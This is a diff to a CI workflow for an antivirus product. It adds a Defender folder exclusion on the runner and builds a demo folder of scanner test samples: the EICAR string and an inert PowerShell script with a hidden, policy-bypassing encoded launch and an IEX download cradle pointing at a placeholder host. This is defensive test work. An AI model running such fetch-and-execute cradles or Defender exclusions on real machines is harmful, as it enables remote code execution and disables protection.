@@ -28,7 +28,18 @@ jobs:
       - name: Build
         run: dotnet build Upline.Security.sln -c Release
 
-      - name: Tests (7 projets)
+      # Environnement de CI uniquement : les tests écrivent le fichier de test EICAR (inoffensif)
+      # dans des dossiers temporaires. On évite que Microsoft Defender du runner ne l'isole avant
+      # que UPLINE SECURITY ne l'analyse. Le produit lui-même ne modifie jamais Defender.
+      - name: CI only - exclude test sample folders from the runner's Defender
+        shell: pwsh
+        run: |
+          $dirs = @((Join-Path ([IO.Path]::GetTempPath()) 'upline-tests'), (Join-Path $env:RUNNER_TEMP 'upline-demo'))
+          foreach ($d in $dirs) { New-Item -ItemType Directory -Force $d | Out-Null }
+          try { Add-MpPreference -ExclusionPath $dirs -ErrorAction Stop; "Exclusions: $($dirs -join ', ')" }
+          catch { "Defender not configurable on this runner: $($_.Exception.Message)" }
+
+      - name: Tests
         run: dotnet test --solution Upline.Security.sln -c Release --no-build
 
       - name: Publish
@@ -56,12 +67,22 @@ jobs:
         shell: pwsh
         run: |
           $out = Join-Path $PWD 'artifacts/screenshots'
-          $p = Start-Process -FilePath ./artifacts/Desktop/Upline.Security.Desktop.exe -ArgumentList @('--capture-screenshots', $out, '--lang', 'fr') -PassThru
+          # Dossier de démonstration : fichier de test EICAR (standard inoffensif, reconstitué ici,
+          # jamais stocké dans le dépôt), script suspect inerte et fichier sain.
+          $demo = Join-Path $env:RUNNER_TEMP 'upline-demo'
+          New-Item -ItemType Directory -Force $demo | Out-Null
+          $eicar = 'X5O!P%@AP[4\PZX54(P^)7CC)7}$' + 'EICAR-STANDARD-' + 'ANTIVIRUS-TEST-FILE!$H+H*'
+          [IO.File]::WriteAllText((Join-Path $demo 'eicar-test.com'), $eicar, [Text.Encoding]::ASCII)
+          $cradle = "# Echantillon de test UPLINE (inerte)`npowershell.exe -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand VABlAHMAdAAgAFUAUABMAEkATgBFACAAaQBuAGUAcgB0AGUAIAB1AG4AaQBxAHUAZQBtAGUAbgB0ACAAcABvAHUAcgAgAGwAZQBzACAAdABlAHMAdABzAA==`n`$p = [Text.Encoding]::Unicode.GetString([Convert]::FromBase64String(`$payload))`nIEX (New-Object Net.WebClient).DownloadString('http://example.invalid/a.ps1')`n"
+          [IO.File]::WriteAllText((Join-Path $demo 'chargeur.ps1'), $cradle)
+          'UPLINE SECURITY - fichier sain.' | Set-Content (Join-Path $demo 'lisez-moi.txt')
+          Get-ChildItem $demo | Format-Table Name, Length
+          $p = Start-Process -FilePath ./artifacts/Desktop/Upline.Security.Desktop.exe -ArgumentList @('--capture-screenshots', $out, '--lang', 'fr', '--demo-scan', $demo) -PassThru
           if (-not $p.WaitForExit(240000)) { $p.Kill(); throw 'Capture timeout' }
           Get-Content (Join-Path $out 'capture.log')
           $count = (Get-ChildItem $out -Filter *.png).Count
           "$count screenshots"
-          if ($count -lt 12) { throw 'Missing screenshots' }
+          if ($count -lt 18) { throw 'Missing screenshots' }
 
       - name: Restart service (stop / start)
         shell: pwsh
